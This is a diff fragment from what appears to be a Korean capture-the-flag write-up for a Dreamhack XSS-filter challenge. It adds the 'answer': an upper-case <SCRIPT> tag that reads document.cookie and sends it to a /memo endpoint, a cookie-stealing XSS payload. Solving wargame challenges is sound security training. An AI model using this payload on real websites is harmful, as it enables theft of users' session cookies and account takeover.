@@ -110,8 +110,8 @@ flag 기능에서 다음과 같은 익스플로잇 코드를 입력하면, 아�
 - tools.dreamhack.games
 
 
-
-
+애는 xss-filter 답
+<SCRIPT>fetch("/memo?memo="+document.cookie);</SCRIPT>
 
 
 
